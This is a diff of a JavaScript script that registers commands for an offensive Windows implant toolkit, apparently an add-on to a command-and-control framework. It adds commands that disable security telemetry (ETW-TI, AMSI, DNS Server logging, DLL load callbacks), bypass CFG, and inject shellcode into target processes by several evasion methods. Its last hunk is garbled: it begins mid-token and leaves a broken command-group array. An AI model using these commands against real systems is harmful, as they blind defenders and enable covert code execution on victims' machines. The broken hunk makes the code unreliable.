@@ -2242,6 +2242,100 @@ cmd_wallpaper_enum.setPreHook(function (id, cmdline) {
 });
 
 /* ------------------------------------------------------------------ */
+/* Sixth batch: evasion, syscall, timer masking and injection         */
+/* ------------------------------------------------------------------ */
+
+var cmd_etwti_patch = ax.create_command("bof-etwti-patch", "Patch or inspect ETW-TI event-write entry points", "bof-etwti-patch status");
+cmd_etwti_patch.addArgString("action", "patch or status", "patch");
+cmd_etwti_patch.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["action"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "etwti-patch")}" ${params}`, "BOF: etwti-patch");
+});
+
+var cmd_amsi_contextpatch = ax.create_command("bof-amsi-contextpatch", "Find and disable AMSI contexts on the heap", "bof-amsi-contextpatch scan");
+cmd_amsi_contextpatch.addArgString("action", "patch or scan", "patch");
+cmd_amsi_contextpatch.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["action"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "amsi-contextpatch")}" ${params}`, "BOF: amsi-contextpatch");
+});
+
+var cmd_dnsserver_log_disable = ax.create_command("bof-dnsserver-log-disable", "Disable or inspect DNS Server debug and event-channel logging", "bof-dnsserver-log-disable status");
+cmd_dnsserver_log_disable.addArgString("action", "disable or status", "disable");
+cmd_dnsserver_log_disable.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["action"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "dnsserver-log-disable")}" ${params}`, "BOF: dnsserver-log-disable");
+});
+
+var cmd_syscall_resolve = ax.create_command("bof-syscall-resolve", "Resolve syscall numbers from the in-memory ntdll image", "bof-syscall-resolve NtOpenProcess,NtCreateThreadEx");
+cmd_syscall_resolve.addArgString("functions", "Comma-separated export list (empty = default set)", "");
+cmd_syscall_resolve.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["functions"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "syscall-resolve")}" ${params}`, "BOF: syscall-resolve");
+});
+
+var cmd_indirect_syscall_exec = ax.create_command("bof-indirect-syscall-exec", "Inject shellcode using indirect syscalls through ntdll gadgets", "bof-indirect-syscall-exec 1234 C:\\temp\\payload.bin");
+cmd_indirect_syscall_exec.addArgInt("pid", "Target process ID", 0);
+cmd_indirect_syscall_exec.addArgString("file", true, "Raw x64 shellcode file");
+cmd_indirect_syscall_exec.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("int,cstr", [parsed_json["pid"], parsed_json["file"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "indirect-syscall-exec")}" ${params}`, "BOF: indirect-syscall-exec");
+});
+
+var cmd_timer_obf = ax.create_command("bof-timer-obf", "Mask a staged shellcode buffer with timer-queue callbacks", "bof-timer-obf C:\\temp\\payload.bin 5");
+cmd_timer_obf.addArgString("file", true, "Raw x64 shellcode file");
+cmd_timer_obf.addArgInt("seconds", "Masking window in seconds", 5);
+cmd_timer_obf.addArgInt("run", "1 to execute the restored payload", 0);
+cmd_timer_obf.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,int,int", [parsed_json["file"], parsed_json["seconds"], parsed_json["run"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "timer-obf")}" ${params}`, "BOF: timer-obf");
+});
+
+var cmd_sleepmask_check = ax.create_command("bof-sleepmask-check", "Check timer-queue readiness and last timer-obf status", "bof-sleepmask-check");
+cmd_sleepmask_check.setPreHook(function (id, cmdline) {
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "sleepmask-check")}"`, "BOF: sleepmask-check");
+});
+
+var cmd_stack_spoof = ax.create_command("bof-stack-spoof", "Inject shellcode with synthetic system call frames and spoofed stack", "bof-stack-spoof 1234 C:\\temp\\payload.bin");
+cmd_stack_spoof.addArgInt("pid", "Target process ID", 0);
+cmd_stack_spoof.addArgString("file", true, "Raw x64 shellcode file");
+cmd_stack_spoof.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("int,cstr", [parsed_json["pid"], parsed_json["file"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "stack-spoof")}" ${params}`, "BOF: stack-spoof");
+});
+
+var cmd_threadless_inject = ax.create_command("bof-threadless-inject", "Run shellcode by patching a remote module export prologue", "bof-threadless-inject 1234 C:\\temp\\payload.bin kernel32.dll CreateFileW");
+cmd_threadless_inject.addArgInt("pid", "Target process ID", 0);
+cmd_threadless_inject.addArgString("file", true, "Raw x64 shellcode file");
+cmd_threadless_inject.addArgString("module", "Target module name", "kernel32.dll");
+cmd_threadless_inject.addArgString("export", "Exported function to hijack", "CreateFileW");
+cmd_threadless_inject.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("int,cstr,cstr,cstr", [parsed_json["pid"], parsed_json["file"], parsed_json["module"], parsed_json["export"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "threadless-inject")}" ${params}`, "BOF: threadless-inject");
+});
+
+var cmd_callback_inject = ax.create_command("bof-callback-inject", "Execute shellcode as a timer or EnumWindows callback", "bof-callback-inject C:\\temp\\payload.bin timer");
+cmd_callback_inject.addArgString("file", true, "Raw x64 shellcode file");
+cmd_callback_inject.addArgString("mode", "timer or enumwindows", "timer");
+cmd_callback_inject.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr", [parsed_json["file"], parsed_json["mode"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "callback-inject")}" ${params}`, "BOF: callback-inject");
+});
+
+var cmd_cfg_bypass = ax.create_command("bof-cfg-bypass", "Inspect CFG/ACG policy and mark an address as a valid call target", "bof-cfg-bypass 0x1f0000");
+cmd_cfg_bypass.addArgString("address", true, "Executable address to register (hex)");
+cmd_cfg_bypass.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["address"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "cfg-bypass")}" ${params}`, "BOF: cfg-bypass");
+});
+
+var cmd_image_loadnotif_evade = ax.create_command("bof-image-loadnotif-evade", "List or remove DLL load-notification callbacks", "bof-image-loadnotif-evade status");
+cmd_image_loadnotif_evade.addArgString("action", "evade or status", "evade");
+cmd_image_loadnotif_evade.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["action"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "image-loadnotif-evade")}" ${params}`, "BOF: image-loadnotif-evade");
+});
+
+/* ------------------------------------------------------------------ */
 /* Registration                                                        */
 /* ------------------------------------------------------------------ */
 
@@ -2337,7 +2431,11 @@ var group_privesc = ax.create_commands_group("AdaptixBOFKit-Privesc-Evasion", [
     cmd_namedpipeimpersonate, cmd_pplkill, cmd_patchntdll, cmd_evtxpatch,
     cmd_privkit, cmd_elevate_trusted, cmd_stomp_pe, cmd_parentless,
     cmd_wdtoggle, cmd_mplog_wipe, cmd_usnjrnl_stomp, cmd_ads_write,
-    cmd_ads_exec, cmd_fiber_exec, cmd_module_stomping, cmd_heap_encrypt
+    cmd_ads_exec, cmd_fiber_exec, cmd_module_stomping, cmd_heap_encrypt,
+    cmd_etwti_patch, cmd_amsi_contextpatch, cmd_dnsserver_log_disable,
+    cmd_syscall_resolve, cmd_indirect_syscall_exec, cmd_timer_obf,
+    cmd_sleepmask_check, cmd_stack_spoof, cmd_threadless_inject,
+    cmd_callback_inject, cmd_cfg_bypass, cmd_image_loadnotif_evade
 ]);
 ax.register_commands_group(group_privesc, ["beacon"], ["windows"], []);
 
@@ -2361,111 +2459,7 @@ var group_post = ax.create_commands_group("AdaptixBOFKit-Post", [
     cmd_filedel_secure, cmd_certstore_drop, cmd_rpcss_token
 ]);
 ax.register_commands_group(group_post, ["beacon"], ["windows"], []);
-son["file"], parsed_json["offset"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "module-stomping")}" ${params}`, "BOF: module-stomping");
-});
-
-var cmd_heap_encrypt = ax.create_command("bof-heap-encrypt", "Stage shellcode encrypted in heap, then decrypt and run it", "bof-heap-encrypt C:\\temp\\payload.bin 5");
-cmd_heap_encrypt.addArgString("file", true, "Raw x64 shellcode file");
-cmd_heap_encrypt.addArgString("delay", "Dormant delay in seconds", "5");
-cmd_heap_encrypt.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr", [parsed_json["file"], parsed_json["delay"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "heap-encrypt")}" ${params}`, "BOF: heap-encrypt");
-});
-
-var cmd_wam_accounts = ax.create_command("bof-wam-accounts", "Enumerate Microsoft Web Account Manager (WAM) accounts for the current user", "bof-wam-accounts");
-cmd_wam_accounts.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wam-accounts")}"`, "BOF: wam-accounts");
-});
-
-var cmd_ai_surface = ax.create_command("bof-ai-surface", "Report installed AI/Copilot components and key-store locations", "bof-ai-surface");
-cmd_ai_surface.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "ai-surface")}"`, "BOF: ai-surface");
-});
-
-var cmd_asr_status = ax.create_command("bof-asr-status", "Report Windows Defender ASR rule state from policy and local settings", "bof-asr-status all");
-cmd_asr_status.addArgString("mode", "all or configured (only show explicitly set rules)", "all");
-cmd_asr_status.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["mode"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "asr-status")}" ${params}`, "BOF: asr-status");
-});
-
-var cmd_wevt_logon_enum = ax.create_command("bof-wevt-logon-enum", "Read recent 4624/4625/4672 Security logon events", "bof-wevt-logon-enum 25");
-cmd_wevt_logon_enum.addArgString("max", "Maximum events to show (default 25)", "");
-cmd_wevt_logon_enum.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["max"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wevt-logon-enum")}" ${params}`, "BOF: wevt-logon-enum");
-});
-
-var cmd_session_view = ax.create_command("bof-session-view", "Detailed Terminal Services sessions matched with LSA logon sessions", "bof-session-view");
-cmd_session_view.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "session-view")}"`, "BOF: session-view");
-});
-
-var cmd_com_probe = ax.create_command("bof-com-probe", "Check COM registration and activation for a CLSID or ProgID", "bof-com-probe WScript.Shell");
-cmd_com_probe.addArgString("clsid", true, "CLSID or ProgID to probe");
-cmd_com_probe.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["clsid"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "com-probe")}" ${params}`, "BOF: com-probe");
-});
-
-var cmd_window_handles_enum = ax.create_command("bof-window-handles-enum", "Enumerate top-level/child window handles and clipboard owner", "bof-window-handles-enum 1234");
-cmd_window_handles_enum.addArgString("pid", "Filter by process ID (empty = all)", "");
-cmd_window_handles_enum.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["pid"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "window-handles-enum")}" ${params}`, "BOF: window-handles-enum");
-});
-
-var cmd_ldapsearch_bofhound = ax.create_command("bof-ldapsearch-bofhound", "LDAP search formatted for BOFHound ingestion", "bof-ldapsearch-bofhound (objectClass=user) sAMAccountName,memberOf");
-cmd_ldapsearch_bofhound.addArgString("filter", true, "LDAP filter");
-cmd_ldapsearch_bofhound.addArgString("attrs", "Comma-separated attributes (empty = BOFHound defaults)", "");
-cmd_ldapsearch_bofhound.addArgString("base", "Search base (empty = defaultNamingContext)", "");
-cmd_ldapsearch_bofhound.addArgString("max", "Maximum results (default 250)", "");
-cmd_ldapsearch_bofhound.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr,cstr,cstr,cstr", [parsed_json["filter"], parsed_json["attrs"], parsed_json["base"], parsed_json["max"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "ldapsearch-bofhound")}" ${params}`, "BOF: ldapsearch-bofhound");
-});
-
-var cmd_certstore_loot = ax.create_command("bof-certstore-loot", "Report private-key certificates with provider, container and exportability", "bof-certstore-loot all");
-cmd_certstore_loot.addArgString("which", "user, machine or all", "all");
-cmd_certstore_loot.setPreHook(function (id, cmdline, parsed_json) {
-    let params = ax.bof_pack("cstr", [parsed_json["which"]]);
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "certstore-loot")}" ${params}`, "BOF: certstore-loot");
-});
-
-var cmd_wallpaper_enum = ax.create_command("bof-wallpaper-enum", "Enumerate per-monitor desktop wallpaper through IDesktopWallpaper", "bof-wallpaper-enum");
-cmd_wallpaper_enum.setPreHook(function (id, cmdline) {
-    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "wallpaper-enum")}"`, "BOF: wallpaper-enum");
-});
-
-/* ------------------------------------------------------------------ */
-/* Registration                                                        */
-/* ------------------------------------------------------------------ */
-
-var group_recon = ax.create_commands_group("AdaptixBOFKit-Recon", [
-    cmd_whoami, cmd_env, cmd_ipconfig, cmd_arp, cmd_netstat, cmd_routeprint,
-    cmd_uptime, cmd_listpipes, cmd_drives, cmd_locale, cmd_resources,
-    cmd_windowlist, cmd_listmods, cmd_sessions, cmd_dir, cmd_proclist,
-    cmd_services, cmd_drivers,
-    cmd_useridletime, cmd_sessioninfo, cmd_regqueryrec, cmd_auditpol,
-    cmd_findmodule, cmd_filterdrivers, cmd_scenum, cmd_regsession,
-    cmd_edrrecon, cmd_enumsysmon, cmd_whereami, cmd_enumrwx,
-    cmd_vulndrivers, cmd_enumdotnet, cmd_safeharbor, cmd_enumdrives, cmd_enumlib,
-    cmd_cacls, cmd_geolocation, cmd_evtxsearch, cmd_finduserhooks,
-    cmd_enumhandles, cmd_enumhandles_alias, cmd_processhandles,
-    cmd_processhandles_alias, cmd_killprocess, cmd_vssenum, cmd_wfpenum,
-    cmd_tasklist, cmd_netconn, cmd_driversigs, cmd_wmi_query, cmd_msi_search,
-    cmd_screenspy, cmd_keylogger, cmd_browserhist, cmd_findcreds,
-    cmd_installedpatches, cmd_namedpipeserver, cmd_envvarhunt, cmd_tokenlist,
-    cmd_heapwalk, cmd_heapsniff, cmd_threadlist, cmd_vamap, cmd_stacktrace,
-    cmd_pebdump, cmd_lsaplugins, cmd_secpackages, cmd_cbtables,
-    cmd_sysinfodump, cmd_objectdir, cmd_kernelobjects, cmd_minifilterenum,
-    cmd_callbackenum, cmd_etwenum, cmd_wdstatus, cmd_amsilist, cmd_ppllist,
-    cmd_shimdb, cmd_bamdump, cmd_amcachehunt, cmd_prefetchlist,
-    cmd_syscachehive, cmd_detecthooks, cmd_findobjects, cmd_consolehist,
-    cmd_installedapps, cmd_shadowstack_check,
-    cmd_sccm_enum, cmd_wsus_check, cmd_netscaler_check, cmd_mdicheck,
-    cmd_aadj_info, cmd_azuread_enum, cmd_mitm6_check, cmd_printercap,
+read_enum, cmd_mitm6_check, cmd_printercap,
     cmd_bitlocker_status, cmd_drivermap, cmd_cfi_check, cmd_rop_gadget_scan,
     cmd_ai_surface, cmd_asr_status, cmd_wevt_logon_enum, cmd_session_view,
     cmd_com_probe, cmd_window_handles_enum, cmd_wallpaper_enum
